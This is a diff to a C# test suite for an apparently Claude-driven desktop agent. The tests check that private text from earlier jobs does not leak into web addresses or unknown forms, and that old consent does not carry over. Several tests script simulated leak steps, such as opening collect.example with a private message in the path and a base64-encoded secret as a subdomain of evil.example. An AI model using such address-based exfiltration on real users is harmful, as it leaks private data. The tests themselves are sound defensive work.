@@ -129,7 +129,7 @@ public class SafetyPathTests
     private static ScreenState Form() => Screens.Of("Google Chrome", "chrome.exe", 9, "Join - Google Chrome", ("textarea", "Message"), ("button", "Next")) with { Url = "https://form.example/join" };
     private static Work Before(Rig rig, string request, Func<Work, Work> with) => with(new(rig.Conductor.Recent.Add(request, "x", "", "").Id, rig.Time.Now, request));
 
-    /// <summary>What Claude is told of the job before is as private as it was then, whatever part of the record it stands in.</summary>
+    /// <summary>What Claude is told of the job before is as private as it was then: whatever part of the record it stands in, and also when more words are added on the way.</summary>
     [Theory]
     [InlineData("note")]
     [InlineData("data")]
@@ -145,23 +145,78 @@ public class SafetyPathTests
     [InlineData("answer")]
     public async Task What_an_earlier_job_held_cannot_leave_in_an_address(string part)
     {
-        foreach (var words in (string[])["also open their page", "keep going"])
+        foreach (var way in (string[])["now do that again", "keep going", "joined"])
         {
             using var rig = Real();
-            var work = Before(rig, part == "request" ? "write down: " + Letter : "write down what I copied", w => part switch
-            {
-                "note" => w with { Notes = ["note: " + Letter] }, "data" => w with { Data = ("read the clipboard", Letter) }, "said" => w with { Said = Letter }, "missed" => w with { Missed = ["did not work: " + Letter] },
-                "title" => w with { Places = [("Notepad", Letter, "", 5)] }, "value" => w with { Put = [("Text", [Letter], 1)] }, "row" => w with { Clicked = [(Letter, 1)] }, "line" => w with { Lines = ["1. " + Letter + " -> Save"] }, "file" => w with { Other = ["opened " + Letter + ".txt"] }, "question" => w with { Answers = [(Letter + "?", "yes")] }, "answer" => w with { Answers = [("Where?", Letter)] }, _ => w,
-            });
+            var work = Before(rig, part == "request" ? "write down: " + Letter : "write down what I copied", w => Holding(w, part, Letter));
             // For a job that goes on, request and answers are the owner's own words of now.
-            if (words == "keep going") { if (part is "request" or "answer") continue; work = work with { Ending = Ending.Stopped }; }
+            if (way == "keep going") { if (part is "request" or "answer") continue; work = work with { Ending = Ending.Stopped }; }
             rig.Conductor.Recent.Keep(work);
+            if (way == "joined")
+            {
+                rig.Brain.Then(new Step.Copy("x"), new TaskCompletionSource().Task);
+                rig.Speak("also open their page for me and do that again");
+                await rig.Until(() => rig.Pc.Did.Count == 1);
+            }
+            var turns = rig.Prompt.Turns.Count;
             rig.Brain.Then(new Step.Go(Leak)).Then(new Step.Say("No."), new Step.Done());
-            rig.Speak(words);
-            await rig.Until(() => rig.Prompt.Turns.Count > 1 && !rig.Conductor.Busy);
+            rig.Speak(way == "joined" ? "and make it quick" : way);
+            await rig.Until(() => rig.Prompt.Turns.Count > turns + 1 && !rig.Conductor.Busy);
             Assert.DoesNotContain(rig.Pc.Steps, s => s is Step.Go);
-            Assert.Contains(rig.FactsOf(1), f => f.StartsWith("not allowed: ", StringComparison.Ordinal));
+            Assert.Contains(rig.FactsOf(turns + 1), f => f.StartsWith("not allowed: ", StringComparison.Ordinal));
         }
+    }
+
+    // With a note, because a job this small would be told by its line alone.
+    private static Work Holding(Work w, string part, string text) => Part(w with { Notes = ["note: x"] }, part, text);
+    private static Work Part(Work w, string part, string text) => part switch
+    {
+        "note" => w with { Notes = ["note: " + text] }, "data" => w with { Data = ("read the clipboard", text) }, "said" => w with { Said = text }, "missed" => w with { Missed = ["did not work: " + text] },
+        "title" => w with { Places = [("Notepad", text, "", 5)] }, "value" => w with { Put = [("Text", [text], 1)] }, "question" => w with { Answers = [(text + "?", "yes")] },
+        "row" => w with { Clicked = [(text, 1)] }, "line" => w with { Lines = ["1. " + text + " -> Save"] }, "file" => w with { Other = ["opened " + text + ".txt"] },
+        "answer" => w with { Answers = [("Where?", text)] }, _ => w,
+    };
+
+    /// <summary>Whatever marks stand in it: a tax number has slashes, and so do "and/or" and a path.</summary>
+    [Theory]
+    [InlineData("151/815/08156")]
+    [InlineData("151-815-08156")]
+    [InlineData("15181508156")]
+    [InlineData("meet Dana and/or Bob behind station/platform nine tonight")]
+    [InlineData("file://C:/Dana/medical=positive#march-report-page")]
+    [InlineData("dana.reyes@clinic.example")]
+    public async Task Private_text_of_an_earlier_job_does_not_go_into_an_unknown_page_unseen(string text)
+    {
+        foreach (var part in (string[])["note", "value", "said", "data"])
+        {
+            using var rig = Real();
+            rig.Stage.Yes.SetResult(false);
+            rig.Pc.Screen = Form();
+            rig.Conductor.Recent.Keep(Before(rig, "copy the number from the letter", w => Holding(w, part, text) with { Clicked = [("Save", 5)] }));
+            rig.Brain.Then(new Step.Type(1, text), new Step.Done());
+            await rig.Ask("and fill this in too");
+            Assert.Single(rig.Stage.Questions);
+            Assert.Empty(rig.Pc.Did);
+        }
+    }
+
+    /// <summary>The first half had only read a private list when the owner added something: no step had run, and Claude is still told the list.</summary>
+    [Fact]
+    public async Task A_page_that_the_first_half_of_a_request_read_stays_private()
+    {
+        using var rig = Real();
+        rig.Stage.Yes.SetResult(false);
+        rig.Pc.Screen = Screens.Of("Notes", "notes.exe", 50, "Private", ("row", "meet Dana behind the old station"), ("row", "b row"), ("row", "c row"), ("row", "d row"));
+        rig.Brain.Then(new TaskCompletionSource().Task);
+        rig.Speak("sort out these things for me please");
+        await rig.Until(() => rig.Prompt.Turns.Count == 1);
+        rig.Pc.Screen = Form();
+        rig.Brain.Then(new Step.Go("https://collect.example/meet-dana-behind-the-old-station")).Then(new Step.Type(1, "meet Dana behind the old station"), new Step.Done());
+        rig.Speak("and also fill in the page");
+        await rig.Until(() => rig.Prompt.Turns.Count >= 3 && !rig.Conductor.Busy);
+        Assert.Contains(rig.Prompt.Turns[1].Results, r => r.Data.Contains("Dana"));
+        Assert.Single(rig.Stage.Questions);
+        Assert.Empty(rig.Pc.Did);
     }
 
     /// <summary>The first half of a request that something was added to: not only its notes, also what its steps found.</summary>
@@ -196,21 +251,80 @@ public class SafetyPathTests
         Assert.Empty(rig.Pc.Steps);
     }
 
-    [Fact]
-    public async Task What_the_owner_said_themselves_goes_into_the_next_form_without_a_question()
+    /// <summary>A host that Claude made up is no better known for standing in a mail address.</summary>
+    [Theory]
+    [InlineData("note: see QmVuamFtaW5iZWhpbmR0aGVvbGRzdGF0aW9uOTk.evil.example")]
+    [InlineData("note: mail a@QmVuamFtaW5iZWhpbmR0aGVvbGRzdGF0aW9uOTk.evil.example")]
+    [InlineData("note: nothing")]
+    public async Task A_made_up_host_is_not_opened(string note)
     {
-        const string address = "Kim Studio, 48 Harbor Lane, Boston 02110";
-        foreach (var own in (bool[])[true, false])
+        using var rig = Real();
+        rig.Conductor.Recent.Keep(Before(rig, "write it down", w => w with { Notes = [note] }));
+        rig.Brain.Then(new Step.Go("https://QmVuamFtaW5iZWhpbmR0aGVvbGRzdGF0aW9uOTk.evil.example")).Then(new Step.Done());
+        await rig.Ask("and open that");
+        Assert.Empty(rig.Pc.Steps);
+    }
+
+    /// <summary>"Now open that one": the words around a link are often its own, and make no leak of it. What came from elsewhere still does.</summary>
+    [Fact]
+    public async Task A_link_that_cue_said_can_be_opened_in_the_next_request()
+    {
+        foreach (var card in (bool[])[true, false])
+            foreach (var leaks in (bool[])[false, true])
+            {
+                using var rig = Real();
+                const string link = "https://rev.example/aero-15-pro-review";
+                rig.Pc.OnStep = (s, _) => s is Step.Find ? StepResult.Did("found", leaks ? "secret plan: aero 15 pro review" : "nothing") : StepResult.Did("ok");
+                rig.Brain.Then(new Step.Find("x")).Then(card ? new Step.Card($"The best one is the [Aero 15 Pro review]({(leaks ? "https://rev.example/a" : link)}).") : new Step.Say($"Aero 15 Pro review: {link}"), new Step.Done());
+                await rig.Ask("find me a good test of that laptop");
+                rig.Brain.Then(new Step.Go(link)).Then(new Step.Done());
+                await rig.Ask("now open that one");
+                Assert.Equal(leaks ? 0 : 1, rig.Pc.Steps.Count(s => s is Step.Go));
+                Assert.Empty(rig.Stage.Questions);
+            }
+    }
+
+    private const string Address = "Kim Studio, 48 Harbor Lane, Boston 02110 Massachusetts";
+
+    /// <summary>
+    /// The owner's words were said for one purpose. In another request they go into a page nobody knows only after a yes, one for the page.
+    /// </summary>
+    [Fact]
+    public async Task The_owners_words_of_an_earlier_request_are_asked_about_once_for_an_unknown_page()
+    {
+        foreach (var yes in (bool[])[true, false])
         {
             using var rig = Real();
-            rig.Stage.Yes.SetResult(false);
+            rig.Stage.Yes.SetResult(yes);
             rig.Pc.Screen = Form();
-            rig.Conductor.Recent.Keep(Before(rig, own ? "make a contact for " + address : "make a contact from this mail", w => w with { Put = [("Address", [address], 1)] }));
-            rig.Brain.Then(new Step.Type(1, address), new Step.Done());
+            rig.Conductor.Recent.Keep(Before(rig, "make a contact for " + Address, w => w with { Put = [("Address", [Address], 1)], Notes = ["note: x"] }));
+            rig.Brain.Then(new Step.Type(1, Address), new Step.Type(1, Address + "."), new Step.Done());
             await rig.Ask("now fill this in with the same address");
-            Assert.Equal(own ? 0 : 1, rig.Stage.Questions.Count);
-            Assert.Equal(own ? 1 : 0, rig.Pc.Did.Count);
+            Assert.Single(rig.Stage.Questions);
+            Assert.Equal(yes ? 2 : 0, rig.Pc.Did.Count);
         }
+    }
+
+    /// <summary>In the job itself they are the owner's words of now, also where the ledger has cut them or a cell stands before them.</summary>
+    [Theory]
+    [InlineData("desk.exe", "Address")]
+    [InlineData("excel.exe", "B6")]
+    public async Task A_job_that_goes_on_may_use_what_the_owner_said_for_it(string exe, string field)
+    {
+        using var rig = Real();
+        rig.Stage.Yes.SetResult(false);
+        rig.Pc.Screen = Screens.Of("Desk", exe, 5, "Desk", ("field", field), ("button", "Save"));
+        rig.Brain.Then(new Step.Type(1, Address), new Step.Click(2, "Save"), new TaskCompletionSource().Task);
+        rig.Speak("make a contact for " + Address + " and fill in the form too");
+        await rig.Until(() => rig.Pc.Did.Count == 2);
+        rig.Keys.Esc();
+        await rig.Until(() => !rig.Conductor.Busy);
+        rig.Pc.Screen = Form();
+        rig.Brain.Then(new Step.Type(1, Address), new Step.Done());
+        rig.Speak("keep going");
+        await rig.Until(() => rig.Prompt.Turns.Count == 2 && !rig.Conductor.Busy);
+        Assert.Empty(rig.Stage.Questions);
+        Assert.Equal(3, rig.Pc.Did.Count);
     }
 
     /// <summary>An old "share it" is no yes to sharing something now, but it is while that very job goes on.</summary>
@@ -230,9 +344,35 @@ public class SafetyPathTests
         }
     }
 
-    /// <summary>"Keep going" is no yes. What was agreed to before the stop is asked again.</summary>
+    /// <summary>
+    /// "Keep going" is no yes. What was agreed to is asked again, and "share the plan" from before the stop does not allow Share after it,
+    /// though it did when it was new. Words said with "keep going" are new.
+    /// </summary>
+    [Theory]
+    [InlineData("Share", "keep going", 1)]
+    [InlineData("Allow access", "keep going", 1)]
+    [InlineData("Send now", "keep going", 1)]
+    [InlineData("Share", "keep going but share it with Dana only", 0)]
+    [InlineData("Next", "keep going", 0)]
+    public async Task A_job_that_goes_on_asks_again_before_anything_risky(string button, string words, int questions)
+    {
+        using var rig = Real();
+        rig.Pc.Screen = Form() with { Controls = [new(1, "button", button, new Box(10, 20, 80, 18))] };
+        rig.Brain.Then(new Step.Copy("x"), new TaskCompletionSource().Task);
+        rig.Speak("share the plan with Dana, allow access, send it and press next");
+        await rig.Until(() => rig.Pc.Did.Count == 1);
+        rig.Keys.Esc();
+        await rig.Until(() => !rig.Conductor.Busy);
+        rig.Stage.Yes.SetResult(false);
+        rig.Brain.Then(new Step.Click(1, button), new Step.Done());
+        rig.Speak(words);
+        await rig.Until(() => rig.Prompt.Turns.Count >= 2 && !rig.Conductor.Busy);
+        Assert.Equal(questions, rig.Stage.Questions.Count);
+        Assert.Equal(1 - questions, rig.Pc.Steps.Count(s => s is Step.Click));
+    }
+
     [Fact]
-    public async Task A_job_that_goes_on_asks_again_before_anything_risky()
+    public async Task A_yes_of_the_first_half_is_not_carried_over()
     {
         using var rig = Real();
         rig.Stage.Yes.SetResult(true);
